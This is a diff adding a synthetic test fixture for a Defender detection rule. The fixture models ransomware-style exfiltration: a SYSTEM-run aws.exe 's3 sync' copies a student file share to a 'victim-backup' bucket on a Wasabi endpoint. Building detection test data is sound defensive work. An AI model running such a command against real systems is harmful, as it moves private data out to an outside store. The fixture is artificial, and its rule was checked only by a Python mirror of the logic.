@@ -1,0 +1,25 @@
+{
+  "synthetic": true,
+  "source": "synthetic; https://ransom-isac.org/blog/eclipse-ransomware-an-affiliates-directory/ ; https://docs.wasabi.com/docs/how-do-i-use-aws-cli-with-wasabi ; https://docs.aws.amazon.com/sdkref/latest/guide/feature-ss-endpoints.html ; https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-deviceprocessevents-table ; https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-devicenetworkevents-table",
+  "platform": "defender",
+  "table": "DeviceNetworkEvents",
+  "label": "malicious",
+  "variant": "Endpoint set in the profile, not on the command line; connection shows the Wasabi host",
+  "expect_alert": true,
+  "result": "not run (no KQL runner in this repo). Python mirror of the rule logic applied to these events: alert, matches expectation",
+  "events": [
+    {
+      "_table": "DeviceNetworkEvents",
+      "Timestamp": "2026-12-02T01:05:00Z",
+      "DeviceId": "synthetic-fs02",
+      "DeviceName": "fs02.corp.example",
+      "ActionType": "ConnectionSuccess",
+      "RemoteUrl": "s3.us-east-1.wasabisys.com",
+      "RemotePort": 443,
+      "InitiatingProcessFileName": "aws.exe",
+      "InitiatingProcessCommandLine": "aws.exe s3 sync \"\\\\fs02\\Shares\\Students\" s3://victim-backup/STU/ --profile w",
+      "InitiatingProcessParentFileName": "powershell.exe",
+      "InitiatingProcessAccountName": "system"
+    }
+  ]
+}
